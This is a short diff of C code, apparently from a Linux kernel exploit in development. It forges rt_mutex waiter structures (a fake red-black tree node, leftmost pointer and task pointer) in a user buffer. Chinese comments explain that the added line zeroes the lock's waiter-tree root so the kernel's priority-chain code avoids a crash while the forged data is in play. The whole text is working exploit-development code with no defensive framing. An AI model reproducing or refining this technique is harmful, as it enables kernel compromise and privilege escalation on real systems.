@@ -2923,6 +2923,13 @@ static void stamp_waiter(void)
             if (getenv("G12_LM_FAKE2")) {
                 uint64_t _fk = _bufa + 0xA0UL;
                 *(uint64_t *)(buf + 0x40) = _fk;              /* lock->waiters.rb_leftmost */
+                /* ★A645: KP2121 证明 erase 之后 chain 还会读 lock->waiters.rb_node(+34c)
+                 * 并解引用 [rb_node+0x40]；树根若是垃圾（0xff…ff，fd_set 位图）就崩。
+                 * ⇒ 把树根与假 leftmost 统一成同一个页内节点。fake+0x40 = buf+0xE0 仍在本页可读。*/
+                /* ★A645b: 改为**树根置 0**。理由：chain+0x34c 读 lock->waiters.rb_node，
+                 * +0x350 `cbz x13,+0x3d0` —— 树根为 0 时直接走安全出口，不再解引用 [x13+0x40]。
+                 * （上一版把它指向假节点，等于让 chain 去读假节点的 prio，反而多一个要求。）*/
+                *(uint64_t *)(buf + 0x38) = 0;                 /* lock->waiters.rb_node = 0 */
                 *(uint64_t *)(buf + 0xA0) = _fk;              /* fake.pc 自指（黑、parent=self） */
                 *(uint64_t *)(buf + 0xD8) = _bufa + 0x28UL;   /* fake+0x38 = fake.lock = 真锁 */
                 *(uint64_t *)(buf + 0xD0) = (uint64_t)g_task; /* fake+0x30 = fake.task */
